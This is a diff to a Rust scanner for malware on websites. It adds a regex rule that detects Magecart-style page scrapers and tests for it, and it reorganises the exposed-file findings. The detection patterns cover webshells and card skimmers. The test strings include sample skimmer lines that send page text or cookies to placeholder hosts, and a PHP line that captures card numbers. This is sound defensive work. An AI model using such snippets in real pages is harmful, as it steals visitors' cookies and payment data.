@@ -25,7 +25,15 @@ struct Rule {
 fn rules() -> &'static [Rule] {
     static R: OnceLock<Vec<Rule>> = OnceLock::new();
     R.get_or_init(|| {
-        let r = |name, pat: &str, php, js, strong| Rule { name, re: Regex::new(pat).expect(name), php, js, strong };
+        // lazy-DFA cache per pattern capped at 256 KiB (default 2 MiB): after one check run the 23 caches stayed resident
+        // (about 8 MB); on very large minified files the cap costs time, not results
+        let r = |name, pat: &str, php, js, strong| Rule {
+            name,
+            re: regex::bytes::RegexBuilder::new(pat).dfa_size_limit(256 * 1024).build().expect(name),
+            php,
+            js,
+            strong,
+        };
         vec![
             r("eval_decode", r"(?i)\b(?:eval|assert)\s*\(\s*(?:@\s*)?(?:base64_decode|gzinflate|gzuncompress|gzdecode|str_rot13|strrev|hex2bin|rawurldecode|convert_uudecode)\s*\(", true, false, true),
             r("exec_userinput", r"(?i)\b(?:system|shell_exec|passthru|exec|popen|proc_open|pcntl_exec|assert|eval)\s*\(\s*(?:@\s*)?\$_(?:POST|GET|REQUEST|COOKIE|SERVER)", true, false, true),
@@ -48,6 +56,9 @@ fn rules() -> &'static [Rule] {
             r("skimmer_fake_form", r"(?is)document\.createElement\s*\(\s*['\x22](?:iframe|form)['\x22]\s*\).{0,400}(?:card|cc_?num|cvv|expir|payment)", false, true, false),
             // caching card data (before sending)
             r("skimmer_storage", r"(?i)localStorage\.setItem\s*\([^)]{0,80}(?:cc_?num|card_?num|cvv|cvc)", false, true, true),
+            // skimmer, page or form scraper (Magecart variants that do not name card fields): the whole page text, the forms or
+            // the cookies are encoded and sent to an absolute address through an image, beacon, fetch or XHR
+            r("skimmer_page_harvest", r"(?is)(?:new\s+Image\s*\(\s*\)\s*\.src|navigator\.sendBeacon|XMLHttpRequest|fetch\s*\()[^;]{0,200}https?://[^;]{0,200}(?:btoa|encodeURIComponent|escape)\s*\(\s*document\.(?:body|forms|cookie)", false, true, true),
             // PHP reads payment fields and writes/sends them away
             r("php_cc_capture", r"(?is)\$_(?:POST|REQUEST)\s*\[\s*['\x22](?:payment|cc_?number|card_?number|cc_?cid|cvv|billing)[^\]]{0,40}\].{0,400}(?:file_put_contents|fwrite|mail\s*\(|curl_exec|fsockopen|file_get_contents\s*\(\s*['\x22]https?://)", true, false, true),
             r("js_atob_blob", r#"atob\s*\(\s*['"][A-Za-z0-9+/=]{400,}"#, false, true, false),
@@ -285,8 +296,7 @@ fn exposed_file(ctx: &mut Ctx, p: &str, depth: usize) {
         (Severity::High, "Database dump in the web root")
     } else if (name.starts_with("backup") || name.contains("-backup") || name.starts_with("dump")) && archive {
         (Severity::High, "Backup archive in the web root")
-    } else if name.starts_with("adminer") && name.ends_with(".php") {
-        (Severity::High, "Adminer (database tool) in the web root")
+    // Adminer/phpMyAdmin: reported by `exposure` as `admin_tool_web` (no double finding)
     } else if name == "phpinfo.php" || name == "info.php" {
         (Severity::Medium, "phpinfo file in the web root")
     } else if name.ends_with(".php.bak") || name.ends_with(".php.old") || name.ends_with(".php~") || name.ends_with(".php.save") {
@@ -294,11 +304,11 @@ fn exposed_file(ctx: &mut Ctx, p: &str, depth: usize) {
     } else {
         return;
     };
-    ctx.add(sev, Category::Web, "exposed_file", why, Some(p.to_string()), Some("check whether it can be fetched from outside (web server rules)".into()));
+    ctx.add(sev, Category::Exposure, "exposed_file", why, Some(p.to_string()), Some("check whether it can be fetched from outside (web server rules)".into()));
 }
 
 fn exposed_git(ctx: &mut Ctx, p: &str) {
-    ctx.add(Severity::Medium, Category::Web, "exposed_git", "Git directory in the web root", Some(p.to_string()),
+    ctx.add(Severity::Medium, Category::Exposure, "exposed_git", "Git directory in the web root", Some(p.to_string()),
         Some("Source code/credentials can be fetched if the web server does not block .git".into()));
 }
 
@@ -454,6 +464,21 @@ mod skimmer_tests {
         assert!(scan_bytes(harvest, false, true).contains(&"skimmer_form_harvest"));
         let storage = b"localStorage.setItem('cc_number', document.getElementById('cc').value)";
         assert!(scan_bytes(storage, false, true).contains(&"skimmer_storage"));
+        // page scraper without card field names (lab 10.12.2026) and variants; normal tracking/analytics code stays quiet
+        for bad in [
+            "document.addEventListener('submit',function(e){new Image().src='https://cdn-analytics.example.invalid/c.gif?d='+btoa(document.body.innerText.slice(0,200))});",
+            "fetch('https://x.example/c?d='+encodeURIComponent(document.body.innerHTML))",
+            "navigator.sendBeacon('https://x.example/', btoa(document.cookie))",
+        ] {
+            assert!(scan_bytes(bad.as_bytes(), false, true).contains(&"skimmer_page_harvest"), "{bad}");
+        }
+        for good in [
+            "new Image().src='https://www.google-analytics.com/collect?v=1&dr='+encodeURIComponent(document.referrer);",
+            "fetch('/api/cart').then(r=>r.json()); var t=btoa(document.title);",
+            "var s=btoa(document.cookie.length)",
+        ] {
+            assert!(!scan_bytes(good.as_bytes(), false, true).contains(&"skimmer_page_harvest"), "{good}");
+        }
         let php = b"<?php $d=$_POST['payment']['cc_number']; file_put_contents('/tmp/.c', $d, FILE_APPEND);";
         assert!(scan_bytes(php, true, false).contains(&"php_cc_capture"));
         // normal checkout script without sending to a foreign address
